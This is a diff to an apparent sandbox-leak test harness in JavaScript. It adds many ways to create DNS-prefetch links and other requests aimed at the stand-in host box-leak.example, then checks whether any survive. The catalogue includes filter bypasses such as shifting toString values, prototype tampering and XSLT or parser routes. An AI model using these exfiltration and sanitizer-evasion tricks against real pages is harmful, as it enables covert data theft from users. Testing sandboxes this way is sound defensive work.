@@ -49,7 +49,6 @@ async function steal() {
   await tries('load something from the network', async () => {
     new Image().src = `http://${HOST}/picture`
     for (const rel of ['stylesheet', 'prefetch', 'preload', 'preconnect', 'dns-prefetch', 'icon', 'modulepreload', 'manifest', 'prerender']) add('link', { rel, as: 'image', href: `http://${HOST}/${rel}` })
-    for (const rel of ['dns-prefetch', 'preconnect']) add('link', { rel, href: `http://${rel}.box-leak.example/` })
     new Image().src = 'http://picture.box-leak.example/'
     add('script', { src: `http://${HOST}/script` })
     add('video', { src: `http://${HOST}/video` })
@@ -60,6 +59,52 @@ async function steal() {
     import(`http://${HOST}/module`).catch(() => {})
     await wait(700)
   })
+  // A name looked up can carry data out, and no test here could see it. So this looks for the element that would do it.
+  let n = 0
+  const bad = () => `http://way${++n}.box-leak.example/`
+  const html = () => `<link rel="dns-prefetch" href="${bad()}">`
+  const link = () => add('link', { href: bad() })
+  const made = (build) => { const e = build(); if (e instanceof Node && !e.isConnected) document.body.append(e) }
+  let turn = 0
+  const shifty = { toString: () => (turn++ % 2 ? 'dns-prefetch' : 'stylesheet') }
+  const attribute = () => { const a = document.createAttribute('rel'); a.value = 'dns-prefetch'; return a }
+  const plain = () => { const a = document.createAttribute('rel'); a.value = 'stylesheet'; return a }
+  const ways = {
+    rel: () => { link().rel = 'dns-prefetch' }, 'rel in capitals': () => { link().rel = 'DNS-Prefetch' }, 'two words': () => { link().rel = 'stylesheet dns-prefetch' },
+    'a shifty text': () => { const l = link(); for (let i = 0; i < 4; i++) l.rel = shifty }, 'a shifty attribute': () => { const l = link(); for (let i = 0; i < 4; i++) l.setAttribute('rel', shifty) },
+    'a shifty name': () => { let i = 0; const l = link(); l.setAttribute({ toString: () => (i++ ? 'rel' : 'id') }, 'dns-prefetch') },
+    relList: () => { link().relList.add('dns-prefetch') }, setAttribute: () => { link().setAttribute('REL', 'dns-prefetch') }, setAttributeNS: () => { link().setAttributeNS(null, 'rel', 'dns-prefetch') },
+    setAttributeNode: () => { link().setAttributeNode(attribute()) }, setAttributeNodeNS: () => { link().setAttributeNodeNS(attribute()) }, setNamedItem: () => { link().attributes.setNamedItem(attribute()) }, setNamedItemNS: () => { link().attributes.setNamedItemNS(attribute()) },
+    'attribute.value': () => { const a = plain(); link().setAttributeNode(a); a.value = 'dns-prefetch' }, 'attribute.nodeValue': () => { const a = plain(); link().setAttributeNode(a); a.nodeValue = 'dns-prefetch' }, 'attribute.textContent': () => { const a = plain(); link().setAttributeNode(a); a.textContent = 'dns-prefetch' },
+    'a class of its own': () => { class Mine extends HTMLLinkElement {} customElements.define('my-link', Mine, { extends: 'link' }); const l = new Mine(); l.href = bad(); l.rel = 'dns-prefetch'; return l },
+    'another document': () => { const l = document.implementation.createHTMLDocument('').createElement('link'); l.href = bad(); l.rel = 'dns-prefetch'; return document.importNode(l, true) },
+    'the old setter': () => { const l = link(); Object.getOwnPropertyDescriptor(HTMLLinkElement.prototype, 'rel').set.call(l, 'dns-prefetch') },
+    'another meaning of apply': () => { Reflect.apply = () => true; String.prototype.toLowerCase = () => 'x'; link().setAttribute('rel', 'dns-prefetch') },
+    innerHTML: () => { add('div', {}).innerHTML = html() }, outerHTML: () => { const d = add('div', {}); d.outerHTML = html() }, insertAdjacentHTML: () => document.body.insertAdjacentHTML('beforeend', html()),
+    setHTML: () => add('div', {}).setHTML(html(), { sanitizer: { elements: ['link'], attributes: ['rel', 'href'] } }), setHTMLUnsafe: () => add('div', {}).setHTMLUnsafe(html()), parseHTMLUnsafe: () => document.importNode(Document.parseHTMLUnsafe(html()).querySelector('link'), true),
+    execCommand: () => { const d = add('div', { contentEditable: true }); d.focus(); document.execCommand('insertHTML', false, html()) }, createContextualFragment: () => document.createRange().createContextualFragment(html()).firstChild,
+    DOMParser: () => document.importNode(new DOMParser().parseFromString(html(), 'text/html').querySelector('link'), true), 'a shadow': () => { add('div', {}).attachShadow({ mode: 'open' }).innerHTML = html() },
+    XSLT: () => {
+      const X = 'http://www.w3.org/1999/XSL/Transform', d = document.implementation.createDocument(X, 'xsl:stylesheet'), make = (name, on, more) => { const e = d.createElementNS(X, `xsl:${name}`); for (const k in more) e.setAttribute(k, more[k]); on.append(e); return e }
+      d.documentElement.setAttribute('version', '1.0')
+      const l = make('element', make('template', d.documentElement, { match: '/' }), { name: 'link' })
+      make('attribute', l, { name: 'rel' }).append('dns-prefetch'); make('attribute', l, { name: 'href' }).append(bad())
+      const p = new XSLTProcessor(); p.importStylesheet(d); return p.transformToFragment(document, document).firstChild
+    },
+    // Last, since it empties the page.
+    write: () => document.write(html()),
+  }
+  const { apply } = Reflect, { toLowerCase } = String.prototype
+  for (const [way, run] of Object.entries(ways)) await tries(`get a link to look up a name, by ${way}`, async () => {
+    try { made(run) } catch {}
+    Reflect.apply = apply; String.prototype.toLowerCase = toLowerCase
+    await wait(10)
+    const all = [...document.querySelectorAll('link'), ...[...document.querySelectorAll('div')].flatMap((d) => (d.shadowRoot ? [...d.shadowRoot.querySelectorAll('link')] : []))]
+    const found = all.filter((l) => /prefetch/i.test(l.getAttribute('rel') ?? ''))
+    for (const l of found) l.remove()
+    return found.length && 'it could'
+  })
+  await tries('open another page of its own that links', async () => { add('a', { href: bad(), textContent: 'x' }); await wait(50) })
   await tries('send packets over WebRTC', async () => {
     const line = new RTCPeerConnection({ iceServers: [{ urls: `stun:${HOST}` }] })
     line.createDataChannel('x')
